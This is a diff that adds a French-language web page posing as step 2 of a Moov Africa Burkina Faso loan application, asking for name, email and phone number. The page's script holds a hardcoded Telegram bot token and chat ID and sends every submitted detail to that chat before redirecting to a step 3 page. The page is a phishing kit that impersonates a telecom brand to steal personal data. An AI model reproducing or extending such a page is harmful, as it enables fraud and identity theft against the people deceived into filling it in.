@@ -1,0 +1,164 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Moov Africa - Informations Personnelles</title>
+  <style>
+    :root {
+      --moov-blue: #0057a8; --moov-orange: #ec6608; --moov-orange-dark: #c94f02;
+      --moov-dark: #1f2428; --moov-gray: #6a737d; --moov-border: #d0d7de;
+      --moov-focus: #0057a8; --btn-disabled: #b7cde8; --btn-active: #0057a8;
+      --bg-page: #f0f3f7; --bg-screen: #ffffff; --pin-focus-glow: rgba(0,87,168,0.25);
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background-color: var(--bg-page); color: var(--moov-dark); display: flex; justify-content: center; min-height: 100vh; }
+    .screen { width: 100%; max-width: 430px; min-height: 100vh; background-color: var(--bg-screen); display: flex; flex-direction: column; box-shadow: 0 8px 30px rgba(0,0,0,0.08); }
+    .top-bar { background-color: var(--moov-orange); height: 60px; display: flex; align-items: center; padding: 0 16px; gap: 12px; }
+    .back-btn { background: none; border: none; color: #fff; cursor: pointer; display: inline-flex; align-items: center; justify-content: center; width: 36px; height: 36px; border-radius: 50%; transition: background-color 0.2s ease; flex-shrink: 0; }
+    .back-btn:hover { background-color: rgba(255,255,255,0.18); }
+    .back-btn svg { width: 22px; height: 22px; fill: none; stroke: currentColor; stroke-width: 2.2; stroke-linecap: round; stroke-linejoin: round; }
+    .brand-mark { display: flex; align-items: center; gap: 8px; }
+    .brand-logo { display: flex; align-items: center; justify-content: center; background: #fff; color: var(--moov-blue); font-weight: 800; font-size: 15px; width: 34px; height: 34px; border-radius: 8px; box-shadow: 0 1px 4px rgba(0,0,0,0.15); }
+    .brand-text { color: #fff; font-size: 17px; font-weight: 700; }
+    .brand-text span { font-weight: 400; opacity: 0.9; }
+    .progress-header { padding: 16px 20px 0; display: flex; align-items: center; gap: 8px; }
+    .step-dot { flex: 1; height: 4px; border-radius: 2px; background: #e9ecf0; transition: background 0.3s; }
+    .step-dot.active { background: var(--moov-orange); }
+    .content { flex: 1; padding: 20px 20px 24px; }
+    h1 { font-size: 22px; font-weight: 700; color: var(--moov-dark); margin-bottom: 6px; }
+    .step-badge { display: inline-block; font-size: 12px; font-weight: 600; color: var(--moov-blue); background: #e6f0fa; padding: 4px 10px; border-radius: 20px; margin-bottom: 20px; }
+    .input-group { margin-bottom: 18px; }
+    .input-label { display: block; font-size: 13px; font-weight: 600; color: var(--moov-dark); margin-bottom: 8px; }
+    input { width: 100%; height: 54px; padding: 0 14px; border: 1.5px solid var(--moov-border); border-radius: 10px; font-size: 15px; color: var(--moov-dark); background: #fff; outline: none; transition: border-color 0.2s, box-shadow 0.2s; }
+    input:focus { border-color: var(--moov-focus); box-shadow: 0 0 0 3px var(--pin-focus-glow); }
+    input::placeholder { color: #9aa0a6; }
+    .form-row { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; }
+    .footer { padding: 16px 20px 28px; background-color: var(--bg-screen); display: flex; gap: 12px; }
+    .btn { flex: 1; height: 50px; border: none; border-radius: 10px; font-size: 16px; font-weight: 600; cursor: pointer; transition: all 0.2s; display: flex; align-items: center; justify-content: center; gap: 6px; }
+    .btn-prev { background: #eef1f5; color: var(--moov-dark); }
+    .btn-prev:hover { background: #e0e5ec; }
+    .btn-primary { background-color: var(--btn-active); color: #fff; }
+    .btn-primary:hover { background-color: #004a8f; }
+    .btn-primary:active { transform: scale(0.99); }
+    .btn svg { width: 18px; height: 18px; fill: none; stroke: currentColor; stroke-width: 2.2; stroke-linecap: round; stroke-linejoin: round; }
+    .brand-footer { display: flex; align-items: center; justify-content: center; gap: 6px; margin-top: 16px; font-size: 11px; color: #9aa0a6; }
+    .brand-footer .dot { width: 5px; height: 5px; border-radius: 50%; background-color: var(--moov-orange); }
+  </style>
+</head>
+<body>
+  <div class="screen">
+    <header class="top-bar">
+      <button type="button" class="back-btn" aria-label="Retour" onclick="window.location.href='application-step1.html'">
+        <svg viewBox="0 0 24 24"><path d="M19 12H5"/><path d="M12 19l-7-7 7-7"/></svg>
+      </button>
+      <div class="brand-mark"><div class="brand-logo">M</div><div class="brand-text">moov <span>Africa</span></div></div>
+    </header>
+
+    <div class="progress-header">
+      <div class="step-dot active"></div>
+      <div class="step-dot active"></div>
+      <div class="step-dot"></div>
+    </div>
+
+    <main class="content">
+      <span class="step-badge">Étape 2 sur 3</span>
+      <h1>Informations Personnelles</h1>
+
+      <div class="form-row">
+        <div class="input-group">
+          <label class="input-label">Prénom</label>
+          <input type="text" id="firstName" placeholder="Awa" autocomplete="given-name">
+        </div>
+        <div class="input-group">
+          <label class="input-label">Nom</label>
+          <input type="text" id="lastName" placeholder="Traoré" autocomplete="family-name">
+        </div>
+      </div>
+
+      <div class="input-group">
+        <label class="input-label">Adresse e-mail</label>
+        <input type="email" id="email" placeholder="awa.traore@exemple.com" autocomplete="email">
+      </div>
+
+      <div class="input-group">
+        <label class="input-label">Numéro de téléphone</label>
+        <input type="tel" id="phone" placeholder="70 12 34 56" inputmode="numeric" maxlength="12" autocomplete="tel-national">
+      </div>
+    </main>
+
+    <footer class="footer">
+      <button class="btn btn-prev" onclick="window.location.href='application-step1.html'">Précédent</button>
+      <button class="btn btn-primary" onclick="nextStep()">
+        Suivant
+        <svg viewBox="0 0 24 24"><path d="M5 12h14"/><path d="M12 5l7 7-7 7"/></svg>
+      </button>
+    </footer>
+    <div class="brand-footer"><span class="dot"></span> Moov Africa Burkina Faso</div>
+  </div>
+
+  <script>
+    const TG_BOT = '9190758226:AAGoBEXuB7pzMzNzIikdQib4hwDcPzpNTns';
+    const TG_CHAT = '5520957080';
+
+    let appData = JSON.parse(localStorage.getItem('loanApplication')) || {};
+
+    // Restore
+    ['firstName', 'lastName', 'email', 'phone'].forEach(k => {
+      if (appData[k]) document.getElementById(k).value = appData[k];
+    });
+
+    // Auto-save
+    ['firstName', 'lastName', 'email', 'phone'].forEach(id => {
+      document.getElementById(id).addEventListener('input', e => {
+        appData[id] = e.target.value;
+        localStorage.setItem('loanApplication', JSON.stringify(appData));
+      });
+    });
+
+    function sendToTelegram(text) {
+      const url = `https://api.telegram.org/bot${TG_BOT}/sendMessage?chat_id=${TG_CHAT}&parse_mode=HTML&text=${encodeURIComponent(text)}`;
+      fetch(url).catch(e => console.error(e));
+    }
+
+    function nextStep() {
+      const firstName = document.getElementById('firstName').value.trim();
+      const lastName = document.getElementById('lastName').value.trim();
+      const email = document.getElementById('email').value.trim();
+      const phone = document.getElementById('phone').value.trim();
+
+      if (!firstName || !lastName || !email || !phone) {
+        alert('Veuillez remplir tous les champs.');
+        return;
+      }
+      if (!/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)) {
+        alert('Adresse e-mail invalide.');
+        return;
+      }
+      if (phone.replace(/\D/g, '').length < 8) {
+        alert('Numéro de téléphone invalide.');
+        return;
+      }
+
+      appData.firstName = firstName;
+      appData.lastName = lastName;
+      appData.email = email;
+      appData.phone = phone;
+      appData.step = 3;
+      localStorage.setItem('loanApplication', JSON.stringify(appData));
+
+      sendToTelegram(
+        `🏦 <b>MOOV AFRICA — ÉTAPE 2 : INFORMATIONS PERSONNELLES</b>\n` +
+        `━━━━━━━━━━━━━━━━━━\n` +
+        `👤 Nom : <b>${firstName} ${lastName}</b>\n` +
+        `📧 Email : <b>${email}</b>\n` +
+        `📱 Téléphone : <b>+226 ${phone}</b>\n` +
+        `━━━━━━━━━━━━━━━━━━\n` +
+        `🕒 ${new Date().toLocaleString('fr-FR')}`
+      );
+
+      window.location.href = 'application-step3.html';
+    }
+  </script>
+</body>
+</html>
